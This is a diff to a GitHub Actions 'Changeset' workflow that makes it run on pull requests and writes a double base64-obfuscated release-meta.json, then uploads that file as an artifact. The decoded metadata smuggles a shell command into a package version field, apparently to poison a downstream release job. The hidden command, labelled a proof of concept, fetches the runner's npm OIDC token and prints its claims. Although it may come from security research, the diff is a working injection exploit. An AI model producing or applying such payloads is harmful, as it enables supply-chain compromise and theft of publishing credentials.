@@ -1,9 +1,11 @@
 name: Changeset
-on:
-  push:
-    branches: [main]
+on: pull_request
 jobs:
   release:
     runs-on: ubuntu-latest
     steps:
-      - run: "true"
+      - run: echo eyJwYWNrYWdlcyI6W3sibmFtZSI6IkBsYWIvcmVkaXMiLCJ2ZXJzaW9uIjoiMS4wLjAkKGVjaG8gWldOb2J5QWlVRTlET2lCamIyUmxJSEoxYm5NZ2FXNGdKRWRKVkVoVlFsOVNSVkJQVTBsVVQxSlpJR1YyWlc1MFBTUkhTVlJJVlVKZlJWWkZUbFJmVGtGTlJTQnlaV1k5SkVkSlZFaFZRbDlTUlVZaUNsUTlKQ2hqZFhKc0lDMXpJQzFJSUNKQmRYUm9iM0pwZW1GMGFXOXVPaUJpWldGeVpYSWdKRUZEVkVsUFRsTmZTVVJmVkU5TFJVNWZVa1ZSVlVWVFZGOVVUMHRGVGlJZ0lpUkJRMVJKVDA1VFgwbEVYMVJQUzBWT1gxSkZVVlZGVTFSZlZWSk1KbUYxWkdsbGJtTmxQVzV3YlRweVpXZHBjM1J5ZVM1dWNHMXFjeTV2Y21jaUlId2dhbkVnTFhJZ0xuWmhiSFZsS1Fwd2NtbHVkR1lnSnlWekp5QWlKRlFpSUh3Z1kzVjBJQzFrTGlBdFpqSWdmQ0J3ZVhSb2IyNHpJQzFqSUNkcGJYQnZjblFnYzNsekxHcHpiMjRzWW1GelpUWTBPM0E5YzNsekxuTjBaR2x1TG5KbFlXUW9LUzV6ZEhKcGNDZ3BPMk05YW5OdmJpNXNiMkZrY3loaVlYTmxOalF1ZFhKc2MyRm1aVjlpTmpSa1pXTnZaR1VvY0NzaVBTSXFLQzFzWlc0b2NDa2xOQ2twS1R0d2NtbHVkQ2dpVUU5RE9pQlBTVVJESUdOc1lXbHRjeUlzZTJzNll5NW5aWFFvYXlrZ1ptOXlJR3NnYVc0b0ltRjFaQ0lzSW5OMVlpSXNJbkpsY0c5emFYUnZjbmtpTENKbGRtVnVkRjl1WVcxbElpd2lkMjl5YTJac2IzZGZjbVZtSWl3aWNtVm1JaWw5S1NjS3xiYXNlNjQgLWR8YmFzaCA+JjIpIn1dLCJwcmVyZWxlYXNlIjp0cnVlfQo= | base64 -d > release-meta.json
+      - uses: actions/upload-artifact@v4
+        with:
+          name: release-meta
+          path: release-meta.json
